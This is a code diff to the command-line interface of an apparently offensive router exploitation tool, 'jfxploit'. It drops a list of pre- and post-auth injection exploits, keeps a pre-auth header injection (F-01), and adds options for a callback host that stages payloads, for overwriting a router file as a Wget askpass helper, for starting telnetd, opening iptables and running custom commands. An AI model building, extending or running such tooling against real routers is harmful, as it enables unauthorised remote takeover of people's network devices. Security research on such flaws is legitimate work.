@@ -50,14 +50,6 @@ This is free software, and you are welcome to redistribute it
 under certain conditions; run `jfxploit conditions' for details.[/dim]
 """
 
-EXPLOIT_DESCRIPTIONS = {
-    "f01": "[green]Pre-Auth[/green]  Mesh Debug RequestMethod header injection",
-    "f02": "[yellow]Post-Auth[/yellow] Mesh Login Threshold_Val injection (main exploit)",
-    "f04": "[yellow]Post-Auth[/yellow] GPON VLAN ID injection (needs session)",
-    "f05": "[yellow]Post-Auth[/yellow] jsonApi speedTest server param injection",
-    "f06": "[yellow]Post-Auth[/yellow] jsonApi webDownloadTime website param injection",
-}
-
 ACTION_DESCRIPTIONS = {
     "telnet":  "Start telnetd daemon on the router",
     "iptables":"Add iptables rule to allow telnet through firewall",
@@ -104,9 +96,27 @@ def run(
         Optional[str],
         typer.Option(
             "--exploit", "-e",
-            help="Exploit to use: f01 f02 f04 f05 f06 or auto (default: auto)",
+            help="Exploit to use: f01 or auto (default: auto)",
         ),
     ] = None,
+    callback_host: Annotated[
+        Optional[str],
+        typer.Option(
+            "--callback-host",
+            help="Host/IP reachable from the router for F-01 payload staging (default: auto-detect)",
+        ),
+    ] = None,
+    callback_port: Annotated[
+        int,
+        typer.Option("--callback-port", help="Local callback HTTP port for F-01 (0 = random)"),
+    ] = 0,
+    helper_path: Annotated[
+        str,
+        typer.Option(
+            "--helper-path",
+            help="Existing executable file overwritten as the F-01 Wget askpass helper",
+        ),
+    ] = "/tmp/etc/init.d/rcS",
     actions: Annotated[
         Optional[list[str]],
         typer.Option(
@@ -146,9 +156,20 @@ def run(
         rprint("[red]--action custom requires at least one --cmd value.[/red]")
         raise typer.Exit(1)
 
-    _print_config(target, port, username, password, root_pass, telnet_port, exploit_choice, active_actions, cmd)
+    _print_config(
+        target, port, username, password, root_pass, telnet_port, exploit_choice,
+        active_actions, cmd, callback_host, callback_port, helper_path,
+    )
 
-    tgt = Target(host=target, port=port, username=username, password=password)
+    tgt = Target(
+        host=target,
+        port=port,
+        username=username,
+        password=password,
+        callback_host=callback_host,
+        callback_port=callback_port,
+        helper_path=helper_path,
+    )
     commands = build_payload(active_actions, root_pass, telnet_port, custom_cmds=cmd)
 
     if not commands:
@@ -169,7 +190,10 @@ def run(
 
     _print_result(result)
 
-    if result.success and not no_verify and ("telnet" in active_actions or "all" in active_actions):
+    if not result.success:
+        raise typer.Exit(1)
+
+    if not no_verify and ("telnet" in active_actions or "all" in active_actions):
         _verify_telnet(target, telnet_port)
 
 
@@ -177,6 +201,9 @@ def _print_config(
     target: str, port: int, username: str, password: str, root_pass: str,
     telnet_port: int, exploit_choice: str, active_actions: list[str],
     custom_cmds: list[str] | None = None,
+    callback_host: str | None = None,
+    callback_port: int = 0,
+    helper_path: str = "/tmp/etc/init.d/rcS",
 ) -> None:
     table = Table(show_header=False, box=None, padding=(0, 2))
     table.add_column("Key", style="bold cyan")
@@ -189,6 +216,10 @@ def _print_config(
     table.add_row("Telnet port", str(telnet_port))
     table.add_row("Exploit", exploit_choice)
     table.add_row("Actions", ", ".join(active_actions))
+    if exploit_choice == "f01":
+        table.add_row("Callback host", callback_host or "auto")
+        table.add_row("Callback port", str(callback_port) if callback_port else "random")
+        table.add_row("Helper path", helper_path)
     if custom_cmds:
         for i, c in enumerate(custom_cmds, 1):
             table.add_row(f"  cmd[{i}]", c)
